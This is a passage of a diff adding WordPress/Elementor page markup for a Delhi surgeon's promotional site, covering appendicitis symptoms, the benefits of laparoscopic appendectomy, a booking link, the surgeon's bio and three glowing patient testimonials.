+				<div class="elementor-element elementor-element-d15b5bf elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="d15b5bf" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-99adc50 elementor-widget elementor-widget-text-editor" data-id="99adc50" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p class="" data-start="4289" data-end="4353">The symptoms of appendicitis can vary, but common signs include:</p><ul data-start="4355" data-end="4979"><li class="" data-start="4355" data-end="4536"><p class="" data-start="4357" data-end="4536"><strong data-start="4357" data-end="4376">Abdominal Pain:</strong> Initially, the pain starts near the belly button and later shifts to the lower right abdomen. This pain typically worsens with movement, coughing, or sneezing.</p></li><li class="" data-start="4540" data-end="4600"><p class="" data-start="4542" data-end="4600"><strong data-start="4542" data-end="4566">Nausea and Vomiting:</strong> Often accompanies abdominal pain.</p></li><li class="" data-start="4604" data-end="4697"><p class="" data-start="4606" data-end="4697"><strong data-start="4606" data-end="4627">Loss of Appetite:</strong> A sudden loss of appetite is common in individuals with appendicitis.</p></li><li class="" data-start="4701" data-end="4786"><p class="" data-start="4703" data-end="4786"><strong data-start="4703" data-end="4713">Fever:</strong> A low-grade fever that gradually worsens as the inflammation progresses.</p></li><li class="" data-start="4790" data-end="4878"><p class="" data-start="4792" data-end="4878"><strong data-start="4792" data-end="4821">Constipation or Diarrhea:</strong> Some patients may experience changes in bowel movements.</p></li><li class="" data-start="4882" data-end="4979"><p class="" data-start="4884" data-end="4979"><strong data-start="4884" data-end="4910">Inability to Pass Gas:</strong> A common sign of appendicitis, as the intestines may become blocked.</p></li></ul><p class="" data-start="4981" data-end="5227">If you experience these symptoms, especially severe pain in the lower right abdomen, it&#8217;s important to seek medical attention immediately. Appendicitis treatment in Delhi is readily available, and early intervention can prevent complications.</p>								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-4965380 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="4965380" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-0f4a482" data-id="0f4a482" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-8ba9bd9 elementor-widget elementor-widget-spacer" data-id="8ba9bd9" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-6a90e1d elementor-widget elementor-widget-heading" data-id="6a90e1d" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Advantages of Laparoscopic Appendix Surgery</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-ed8f381 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="ed8f381" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-6bb7e3d elementor-widget elementor-widget-text-editor" data-id="6bb7e3d" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p class="" data-start="6019" data-end="6173">Laparoscopic appendectomy offers several advantages over traditional open surgery, making it a preferred choice for many patients. These benefits include:</p><ul data-start="6175" data-end="6918"><li class="" data-start="6175" data-end="6253"><p class="" data-start="6177" data-end="6253"><strong data-start="6177" data-end="6200">Minimally Invasive:</strong> Smaller incisions result in less trauma to the body.</p></li><li class="" data-start="6257" data-end="6361"><p class="" data-start="6259" data-end="6361"><strong data-start="6259" data-end="6276">Reduced Pain:</strong> Patients experience significantly less post-operative pain compared to open surgery.</p></li><li class="" data-start="6365" data-end="6530"><p class="" data-start="6367" data-end="6530"><strong data-start="6367" data-end="6387">Faster Recovery:</strong> The minimally invasive nature of the surgery allows for quicker recovery times, enabling patients to return to their normal activities sooner.</p></li><li class="" data-start="6534" data-end="6639"><p class="" data-start="6536" data-end="6639"><strong data-start="6536" data-end="6557">Minimal Scarring:</strong> Smaller incisions mean less visible scarring, providing better cosmetic outcomes.</p></li><li class="" data-start="6643" data-end="6757"><p class="" data-start="6645" data-end="6757"><strong data-start="6645" data-end="6673">Lower Risk of Infection:</strong> With fewer and smaller incisions, there’s a reduced risk of infection post-surgery.</p></li><li class="" data-start="6759" data-end="6918"><p class="" data-start="6761" data-end="6918"><strong data-start="6761" data-end="6792">Quicker Hospital Discharge:</strong> Many patients are discharged the same day or the day after surgery, with a much shorter hospital stay than with open surgery.</p></li></ul><p class="" data-start="6920" data-end="7099">Choosing the Leading Appendix Surgeon in Delhi who specializes in laparoscopic techniques can significantly enhance the outcomes of the surgery and improve your recovery process.</p>								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-047ea5b elementor-section-content-middle elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="047ea5b" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-wide">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-bd743e1" data-id="bd743e1" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-2e86eb2 elementor-widget__width-auto elementor-widget-tablet__width-initial elementor-widget elementor-widget-text-editor" data-id="2e86eb2" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p><b>Get back to your health with our Top Apendix Surgeon in Delhi. Schedule an appointment!</b></p>								</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-5129678" data-id="5129678" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-26b312b elementor-align-center elementor-widget elementor-widget-button" data-id="26b312b" data-element_type="widget" data-e-type="widget" data-widget_type="button.default">
+				<div class="elementor-widget-container">
+									<div class="elementor-button-wrapper">
+					<a class="elementor-button elementor-button-link elementor-size-sm" href="https://wa.me/919891209609" target="_blank" rel="noopener">
+						<span class="elementor-button-content-wrapper">
+									<span class="elementor-button-text">Book Now</span>
+					</span>
+					</a>
+				</div>
+								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-d575fee elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="d575fee" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-336d159" data-id="336d159" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-ba086eb elementor-widget elementor-widget-spacer" data-id="ba086eb" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-0e2a2f5 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="0e2a2f5" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-f34837c" data-id="f34837c" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-d057a45 elementor-widget elementor-widget-image" data-id="d057a45" data-element_type="widget" data-e-type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img decoding="async" src="/wp-content/uploads/elementor/thumbs/cropped-cropped-profile_pic_plal-ra1eto5i00pgvib05o3pl1ou1tqmtj8x7026x6gk2o.jpeg" title="cropped-cropped-profile_pic_plal.jpeg" alt="cropped-cropped-profile_pic_plal.jpeg" class="elementor-animation-bob" loading="lazy" />															</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-6d83689" data-id="6d83689" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-98d41a4 elementor-widget elementor-widget-spacer" data-id="98d41a4" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-49aaff7 elementor-widget elementor-widget-heading" data-id="49aaff7" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Why Dr. Pawanindra Lal is the Leading Appendix Surgeon in Delhi?</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-9cdfca9 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="9cdfca9" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-340749c elementor-widget elementor-widget-text-editor" data-id="340749c" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p class="" data-start="68" data-end="511">When it comes to finding the Leading Appendix Surgeon in Delhi, Dr. Pawanindra Lal is widely recognized for his expertise in treating appendicitis. With 35+ years of experience in complex abdominal surgeries, Dr. Lal is known for his precision and skill, particularly in performing laparoscopic appendectomy, a minimally invasive procedure that offers faster recovery, reduced pain, and minimal scarring. His patient-centered approach ensures that each individual receives tailored care, and his use of the latest surgical techniques has contributed to his strong reputation in the medical community. Dr. Lal’s commitment to providing excellent surgical outcomes makes him a trusted and highly recommended choice for anyone in need of appendix surgery.</p>								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-2ed4960 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="2ed4960" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-ba36be8" data-id="ba36be8" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-b6ad4c4 elementor-widget elementor-widget-spacer" data-id="b6ad4c4" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-d2be85b elementor-widget elementor-widget-heading" data-id="d2be85b" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Our Happy Patients</h2>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-4705b5d elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="4705b5d" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-a460abc" data-id="a460abc" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-360119a elementor-widget elementor-widget-elementskit-testimonial" data-id="360119a" data-element_type="widget" data-e-type="widget" data-widget_type="elementskit-testimonial.default">
+				<div class="elementor-widget-container">
+					<div class="ekit-wid-con" ><div class="elementskit-testimonial-slider ekit-testimonia-style-4 arrow_inside " data-config="{&quot;rtl&quot;:false,&quot;arrows&quot;:false,&quot;dots&quot;:false,&quot;pauseOnHover&quot;:true,&quot;autoplay&quot;:true,&quot;speed&quot;:1000,&quot;slidesPerGroup&quot;:1,&quot;slidesPerView&quot;:1,&quot;loop&quot;:false,&quot;spaceBetween&quot;:15,&quot;breakpoints&quot;:{&quot;320&quot;:{&quot;slidesPerView&quot;:1,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:10},&quot;768&quot;:{&quot;slidesPerView&quot;:2,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:10},&quot;1024&quot;:{&quot;slidesPerView&quot;:1,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:15}}}">
+	<div class="ekit-main-swiper swiper">
+		<div class="swiper-wrapper">
+							<div class="swiper-slide">
+					<div class="swiper-slide-inner">
+						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-78a6de4" >
+							<div class="elementskit-commentor-bio ">
+																	
+																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
+											<img decoding="async" width="2560" height="1707" src="/wp-content/uploads/2025/05/pexels-photo-906106-906106-scaled.jpg" class="attachment-full size-full" alt="A young woman walks down a colorful autumn forest path, surrounded by vibrant leaves." srcset="/wp-content/uploads/2025/05/pexels-photo-906106-906106-scaled.jpg 2560w, /wp-content/uploads/2025/05/pexels-photo-906106-906106-300x200.jpg 300w, /wp-content/uploads/2025/05/pexels-photo-906106-906106-1024x683.jpg 1024w, /wp-content/uploads/2025/05/pexels-photo-906106-906106-768x512.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-906106-906106-1536x1024.jpg 1536w, /wp-content/uploads/2025/05/pexels-photo-906106-906106-2048x1365.jpg 2048w" sizes="(max-width: 2560px) 100vw, 2560px" />										</div>
+																									<span class="elementskit-profile-info">
+									<strong class="elementskit-author-name">Ananya Sharma</strong>
+									<span class="elementskit-author-des">Patient</span>
+								</span>
+							</div>
+							<div class="elementskit-commentor-content">
+																	
+									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
+										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
+
+																									<p>I had a great experience with Dr. Pawanindra Lal, who is undoubtedly the Leading Appendix Surgeon in Delhi. I was diagnosed with appendicitis and needed surgery. Dr. Lal made me feel at ease throughout the process. The laparoscopic surgery went smoothly, and my recovery was quicker than I expected. I highly recommend him for anyone needing surgery.</p>
+																									<ul class="elementskit-stars">
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																			</ul>
+															</div><!-- .commentor-content END -->
+						</div>
+					</div>
+				</div>
+							<div class="swiper-slide">
+					<div class="swiper-slide-inner">
+						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-2b21565" >
+							<div class="elementskit-commentor-bio ">
+																	
+																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
+											<img loading="lazy" decoding="async" width="1707" height="2560" src="/wp-content/uploads/2025/05/pexels-photo-2747267-2747267-scaled.jpg" class="attachment-full size-full" alt="Charming woman in traditional attire posing against a rustic brick wall, showcasing elegance and cultural heritage." srcset="/wp-content/uploads/2025/05/pexels-photo-2747267-2747267-scaled.jpg 1707w, /wp-content/uploads/2025/05/pexels-photo-2747267-2747267-200x300.jpg 200w, /wp-content/uploads/2025/05/pexels-photo-2747267-2747267-683x1024.jpg 683w, /wp-content/uploads/2025/05/pexels-photo-2747267-2747267-768x1152.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-2747267-2747267-1024x1536.jpg 1024w, /wp-content/uploads/2025/05/pexels-photo-2747267-2747267-1365x2048.jpg 1365w" sizes="(max-width: 1707px) 100vw, 1707px" />										</div>
+																									<span class="elementskit-profile-info">
+									<strong class="elementskit-author-name">Priya Mehta</strong>
+									<span class="elementskit-author-des">Patient</span>
+								</span>
+							</div>
+							<div class="elementskit-commentor-content">
+																	
+									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
+										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
+
+																									<p>I am so grateful to Dr. Pawanindra Lal for his expertise in performing my Appendix Surgery in Delhi. The laparoscopic procedure was very minimally invasive, and I experienced very little pain post-surgery. Dr. Lal's care and attention to detail made the entire experience stress-free. I would definitely recommend him to anyone in need of a reliable surgeon.</p>
+																									<ul class="elementskit-stars">
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																			</ul>
+															</div><!-- .commentor-content END -->
+						</div>
+					</div>
+				</div>
+							<div class="swiper-slide">
+					<div class="swiper-slide-inner">
+						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-195aea9" >
+							<div class="elementskit-commentor-bio ">
+																	
+																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
+											<img loading="lazy" decoding="async" width="1707" height="2560" src="/wp-content/uploads/2025/05/pexels-photo-3215733-3215733-scaled.jpg" class="attachment-full size-full" alt="A stylish man with sunglasses and tattoos sitting outdoors, smiling on a rooftop." srcset="/wp-content/uploads/2025/05/pexels-photo-3215733-3215733-scaled.jpg 1707w, /wp-content/uploads/2025/05/pexels-photo-3215733-3215733-200x300.jpg 200w, /wp-content/uploads/2025/05/pexels-photo-3215733-3215733-683x1024.jpg 683w, /wp-content/uploads/2025/05/pexels-photo-3215733-3215733-768x1152.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-3215733-3215733-1024x1536.jpg 1024w, /wp-content/uploads/2025/05/pexels-photo-3215733-3215733-1365x2048.jpg 1365w" sizes="(max-width: 1707px) 100vw, 1707px" />										</div>
+																									<span class="elementskit-profile-info">
+									<strong class="elementskit-author-name">Sunil Verma</strong>
+									<span class="elementskit-author-des">Patient</span>
+								</span>
+							</div>
+							<div class="elementskit-commentor-content">
+																	
+									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
+										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
+
+																									<p>When I was diagnosed with appendicitis, I was quite nervous about surgery. However, Dr. Pawanindra Lal, the Leading Appendix Surgeon in Delhi, took the time to explain everything to me and reassured me throughout the process. The surgery was smooth, and the recovery was much quicker than I expected. I couldn’t have asked for a better surgeon</p>
+																									<ul class="elementskit-stars">
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
+																			</ul>
+															</div><!-- .commentor-content END -->
+						</div>
+					</div>
+				</div>
+					</div>
+
+		
+			</div>
+</div></div>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-9a30556 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="9a30556" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-23bbeb6" data-id="23bbeb6" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-51e9c9d elementor-widget elementor-widget-spacer" data-id="51e9c9d" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-92bb97c elementor-widget elementor-widget-heading" data-id="92bb97c" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">FAQ's</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-4f978d1 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="4f978d1" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+					</div>
+		</div>
